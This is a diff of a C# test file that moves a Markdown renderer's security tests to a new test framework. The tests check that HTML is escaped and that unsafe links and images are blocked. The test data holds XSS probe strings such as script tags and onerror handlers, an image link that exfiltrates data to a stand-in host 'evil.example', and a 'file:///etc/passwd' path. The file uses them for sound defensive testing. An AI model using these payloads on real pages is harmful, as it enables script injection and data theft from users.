@@ -2,184 +2,207 @@ using BlazeHarness.Web.Services;
 
 namespace BlazeHarness.Web.Tests.Unit.Services;
 
-public sealed class MarkdownRendererTests
+internal sealed class MarkdownRendererTests
 {
     private readonly MarkdownRenderer _sut = new();
 
-    [Fact]
-    public void ToHtml_BasicMarkdown_Renders()
+    [Test]
+    public async Task ToHtml_BasicMarkdown_Renders()
     {
         // Act
         var html = _sut.ToHtml("# Title\n\nSome **bold** text.\n\n- one\n- two");
 
         // Assert
-        html.Should().Contain("<h1>Title</h1>").And.Contain("<strong>bold</strong>").And.Contain("<li>one</li>");
+        await Assert.That(html)
+            .Contains("<h1>Title</h1>")
+            .And.Contains("<strong>bold</strong>")
+            .And.Contains("<li>one</li>");
     }
 
-    [Theory]
-    [InlineData("<script>alert(1)</script>")]
-    [InlineData("<img src=x onerror=alert(1)>")]
-    [InlineData("<div onclick=\"x()\">hi</div>")]
-    public void ToHtml_RawHtml_IsEscaped(string input)
+    [Test]
+    [Arguments("<script>alert(1)</script>")]
+    [Arguments("<img src=x onerror=alert(1)>")]
+    [Arguments("<div onclick=\"x()\">hi</div>")]
+    public async Task ToHtml_RawHtml_IsEscaped(string input)
     {
         // Act
         var html = _sut.ToHtml(input);
 
         // Assert
-        html.Should().NotContain("<script").And.NotContain("<img").And.NotContain("<div onclick");
-        html.Should().Contain("&lt;");
+        await Assert.That(html)
+            .DoesNotContain("<script")
+            .And.DoesNotContain("<img")
+            .And.DoesNotContain("<div onclick")
+            .And.Contains("&lt;");
     }
 
-    [Theory]
-    [InlineData("[click](javascript:alert(1))")]
-    [InlineData("[click](JaVaScRiPt:alert(1))")]
-    [InlineData("[click](data:text/html;base64,AAAA)")]
-    [InlineData("[click](vbscript:x)")]
-    [InlineData("[click](/relative/path)")]
-    [InlineData("<javascript:alert(1)>")]
-    public void ToHtml_UnsafeLink_IsNotAnAnchor(string input)
+    [Test]
+    [Arguments("[click](javascript:alert(1))")]
+    [Arguments("[click](JaVaScRiPt:alert(1))")]
+    [Arguments("[click](data:text/html;base64,AAAA)")]
+    [Arguments("[click](vbscript:x)")]
+    [Arguments("[click](/relative/path)")]
+    [Arguments("<javascript:alert(1)>")]
+    public async Task ToHtml_UnsafeLink_IsNotAnAnchor(string input)
     {
         // Act
         var html = _sut.ToHtml(input);
 
         // Assert
-        html.Should().NotContain("<a ").And.NotContain("href=");
+        await Assert.That(html).DoesNotContain("<a ");
+        await Assert.That(html).DoesNotContain("href=");
     }
 
-    [Fact]
-    public void ToHtml_UnsafeLink_KeepsVisibleText()
+    [Test]
+    public async Task ToHtml_UnsafeLink_KeepsVisibleText()
     {
         // Act
         var html = _sut.ToHtml("[click me](javascript:alert(1))");
 
         // Assert
-        html.Should().Contain("click me");
+        await Assert.That(html).Contains("click me");
     }
 
-    [Theory]
-    [InlineData("[site](https://example.com/a?b=1)", "https://example.com/a?b=1")]
-    [InlineData("[mail](mailto:a@example.com)", "mailto:a@example.com")]
-    [InlineData("<https://example.com>", "https://example.com")]
-    [InlineData("see https://example.com now", "https://example.com")]
-    public void ToHtml_SafeLink_OpensSafelyInANewTab(string input, string href)
+    [Test]
+    [Arguments("[site](https://example.com/a?b=1)", "https://example.com/a?b=1")]
+    [Arguments("[mail](mailto:a@example.com)", "mailto:a@example.com")]
+    [Arguments("<https://example.com>", "https://example.com")]
+    [Arguments("see https://example.com now", "https://example.com")]
+    public async Task ToHtml_SafeLink_OpensSafelyInANewTab(string input, string href)
     {
         // Act
         var html = _sut.ToHtml(input);
 
         // Assert
-        html.Should().Contain($"href=\"{href}\"").And.Contain("rel=\"noopener noreferrer nofollow\"").And.Contain("target=\"_blank\"");
+        await Assert.That(html)
+            .Contains($"href=\"{href}\"")
+            .And.Contains("rel=\"noopener noreferrer nofollow\"")
+            .And.Contains("target=\"_blank\"");
     }
 
-    [Fact]
-    public void ToHtml_RemoteImage_BecomesALinkAndNeverAnImageTag()
+    [Test]
+    public async Task ToHtml_RemoteImage_BecomesALinkAndNeverAnImageTag()
     {
         // Act
         var html = _sut.ToHtml("![a chart](https://evil.example/steal?data=secret)");
 
         // Assert
-        html.Should().NotContain("<img");
-        html.Should().Contain("<a ").And.Contain("a chart");
+        await Assert.That(html)
+            .DoesNotContain("<img")
+            .And.Contains("<a ")
+            .And.Contains("a chart");
     }
 
-    [Theory]
-    [InlineData("out/chart.png", "api/chats/s1/files?path=out%2Fchart.png")]
-    [InlineData("/home/me/proj/chart.png", "api/chats/s1/files?path=%2Fhome%2Fme%2Fproj%2Fchart.png")]
-    [InlineData("C:/proj/chart.png", "api/chats/s1/files?path=C%3A%2Fproj%2Fchart.png")]
-    public void ToHtml_ImagePathWithAChat_PointsAtTheFolderEndpoint(string path, string expected)
+    [Test]
+    [Arguments("out/chart.png", "api/chats/s1/files?path=out%2Fchart.png")]
+    [Arguments("/home/me/proj/chart.png", "api/chats/s1/files?path=%2Fhome%2Fme%2Fproj%2Fchart.png")]
+    [Arguments("C:/proj/chart.png", "api/chats/s1/files?path=C%3A%2Fproj%2Fchart.png")]
+    public async Task ToHtml_ImagePathWithAChat_PointsAtTheFolderEndpoint(string path, string expected)
     {
         // Act
         var html = _sut.ToHtml($"![a chart]({path})", "s1");
 
         // Assert
-        html.Should().Contain($"<img src=\"{expected}\"").And.Contain("alt=\"a chart\"").And.Contain("class=\"msg-image\"");
+        await Assert.That(html)
+            .Contains($"<img src=\"{expected}\"")
+            .And.Contains("alt=\"a chart\"")
+            .And.Contains("class=\"msg-image\"");
     }
 
-    [Theory]
-    [InlineData("https://evil.example/a.png")]
-    [InlineData("//evil.example/a.png")]
-    [InlineData("data:image/png;base64,AAAA")]
-    [InlineData("file:///etc/passwd")]
+    [Test]
+    [Arguments("https://evil.example/a.png")]
+    [Arguments("//evil.example/a.png")]
+    [Arguments("data:image/png;base64,AAAA")]
+    [Arguments("file:///etc/passwd")]
 #pragma warning disable CA1054 // InlineData requires string constants.
-    public void ToHtml_ImageThatIsAUrlWithAChat_IsNeverLoaded(string url)
+    public async Task ToHtml_ImageThatIsAUrlWithAChat_IsNeverLoaded(string url)
 #pragma warning restore CA1054
     {
         // Act
         var html = _sut.ToHtml($"![x]({url})", "s1");
 
         // Assert
-        html.Should().NotContain("<img");
+        await Assert.That(html).DoesNotContain("<img");
     }
 
-    [Fact]
-    public void ToHtml_ImagePathWithoutAChat_IsNeverLoaded()
+    [Test]
+    public async Task ToHtml_ImagePathWithoutAChat_IsNeverLoaded()
     {
         // Act
         var html = _sut.ToHtml("![x](out/chart.png)");
 
         // Assert
-        html.Should().NotContain("<img");
+        await Assert.That(html).DoesNotContain("<img");
     }
 
-    [Fact]
-    public void ToHtml_ImageWithUnsafeUrl_ShowsOnlyAltText()
+    [Test]
+    public async Task ToHtml_ImageWithUnsafeUrl_ShowsOnlyAltText()
     {
         // Act
         var html = _sut.ToHtml("![alt text](javascript:alert(1))");
 
         // Assert
-        html.Should().NotContain("<img").And.NotContain("<a ").And.Contain("alt text");
+        await Assert.That(html)
+            .DoesNotContain("<img")
+            .And.DoesNotContain("<a ")
+            .And.Contains("alt text");
     }
 
-    [Fact]
-    public void ToHtml_AttributeSyntax_IsNotInterpreted()
+    [Test]
+    public async Task ToHtml_AttributeSyntax_IsNotInterpreted()
     {
         // Act
         var html = _sut.ToHtml("[link](https://example.com){onclick=\"x()\"}");
 
         // Assert
-        html.Should().NotContain("onclick=\"x()\"");
+        await Assert.That(html).DoesNotContain("onclick=\"x()\"");
     }
 
-    [Fact]
-    public void ToHtml_CodeBlock_HasCopyButtonAndEscapedCode()
+    [Test]
+    public async Task ToHtml_CodeBlock_HasCopyButtonAndEscapedCode()
     {
         // Act
         var html = _sut.ToHtml("```csharp\nvar x = \"<b>\";\n```");
 
         // Assert
-        html.Should().Contain("data-copy").And.Contain("language-csharp").And.Contain("&lt;b&gt;");
+        await Assert.That(html)
+            .Contains("data-copy")
+            .And.Contains("language-csharp")
+            .And.Contains("&lt;b&gt;");
     }
 
-    [Fact]
-    public void ToHtml_Table_Renders()
+    [Test]
+    public async Task ToHtml_Table_Renders()
     {
         // Act
         var html = _sut.ToHtml("| a | b |\n|---|---|\n| 1 | 2 |");
 
         // Assert
-        html.Should().Contain("<table>").And.Contain("<td>1</td>");
+        await Assert.That(html).Contains("<table>");
+        await Assert.That(html).Contains("<td>1</td>");
     }
 
-    [Fact]
-    public void ToHtml_Empty_ReturnsEmpty()
+    [Test]
+    public async Task ToHtml_Empty_ReturnsEmpty()
     {
         // Act and assert
-        _sut.ToHtml(string.Empty).Should().BeEmpty();
+        await Assert.That(_sut.ToHtml(string.Empty)).IsEmpty();
     }
 
-    [Fact]
-    public void ToCachedHtml_SameText_ReturnsSameResult()
+    [Test]
+    public async Task ToCachedHtml_SameText_ReturnsSameResult()
     {
         // Act
         var first = _sut.ToCachedHtml("some **text**");
         var second = _sut.ToCachedHtml("some **text**");
 
         // Assert
-        second.Should().Be(first).And.Contain("<strong>text</strong>");
+        await Assert.That(second).IsEqualTo(first);
+        await Assert.That(second).Contains("<strong>text</strong>");
     }
 
-    [Fact]
-    public void ToCachedHtml_DifferentUiCultures_RendersCopyLabelForEachCulture()
+    [Test]
+    public async Task ToCachedHtml_DifferentUiCultures_RendersCopyLabelForEachCulture()
     {
         // Arrange
         const string Code = "```csharp\nvar x = 1;\n```";
@@ -193,7 +216,7 @@ public sealed class MarkdownRendererTests
             var ru = _sut.ToCachedHtml(Code);
 
             // Assert
-            ru.Should().NotBe(en);
+            await Assert.That(ru).IsNotEqualTo(en);
         }
         finally
         {
@@ -201,45 +224,49 @@ public sealed class MarkdownRendererTests
         }
     }
 
-    [Fact]
-    public void ToCachedHtml_ManyDistinctTexts_StillRendersCorrectly()
+    [Test]
+    public async Task ToCachedHtml_ManyDistinctTexts_StillRendersCorrectly()
     {
         // Act
         var results = Enumerable.Range(0, 600).Select(i => _sut.ToCachedHtml($"text {i}")).ToList();
 
         // Assert
-        results[0].Should().Contain("text 0");
-        results[599].Should().Contain("text 599");
-        _sut.ToCachedHtml("text 0").Should().Contain("text 0");
+        await Assert.That(results[0]).Contains("text 0");
+        await Assert.That(results[599]).Contains("text 599");
+        await Assert.That(_sut.ToCachedHtml("text 0")).Contains("text 0");
     }
 
-    [Fact]
-    public void ToHtml_FencedCodeInKnownLanguage_IsColoredAndKeepsCopyButton()
+    [Test]
+    public async Task ToHtml_FencedCodeInKnownLanguage_IsColoredAndKeepsCopyButton()
     {
         // Act
         var html = _sut.ToHtml("```csharp\nclass A { }\n```");
 
         // Assert
-        html.Should().Contain("<code class=\"language-csharp\">").And.Contain("tok-keyword").And.Contain("data-copy");
+        await Assert.That(html)
+            .Contains("<code class=\"language-csharp\">")
+            .And.Contains("tok-keyword")
+            .And.Contains("data-copy");
     }
 
-    [Fact]
-    public void ToHtml_FencedCodeInUnknownLanguage_IsShownAsPlainText()
+    [Test]
+    public async Task ToHtml_FencedCodeInUnknownLanguage_IsShownAsPlainText()
     {
         // Act
         var html = _sut.ToHtml("```cobol\nIF A < B STOP RUN.\n```");
 
         // Assert
-        html.Should().Contain("IF A &lt; B STOP RUN.").And.NotContain("tok-");
+        await Assert.That(html).Contains("IF A &lt; B STOP RUN.");
+        await Assert.That(html).DoesNotContain("tok-");
     }
 
-    [Fact]
-    public void ToHtml_FencedCodeWithMarkup_CannotInjectElements()
+    [Test]
+    public async Task ToHtml_FencedCodeWithMarkup_CannotInjectElements()
     {
         // Act
         var html = _sut.ToHtml("```html\n<img src=x onerror=alert(1)>\n```");
 
         // Assert
-        html.Should().NotContain("<img");
+        await Assert.That(html).DoesNotContain("<img");
     }
 }
